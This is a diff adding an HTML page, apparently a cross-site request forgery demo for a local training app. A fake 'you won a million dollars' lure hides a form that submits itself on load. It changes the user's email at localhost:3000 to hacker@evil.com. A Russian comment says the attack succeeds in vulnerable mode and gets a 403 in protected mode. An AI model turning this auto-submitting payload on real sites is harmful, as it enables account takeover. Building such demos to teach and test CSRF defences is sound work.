@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Вредоносная страница</title>
+</head>
+<body>
+  <h1>Вы выиграли миллион долларов!</h1>
+  <!-- В уязвимом режиме атака сработает, в защищённом — получит 403 -->
+  <form action="http://localhost:3000/update-email" method="POST">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body>
+</html>
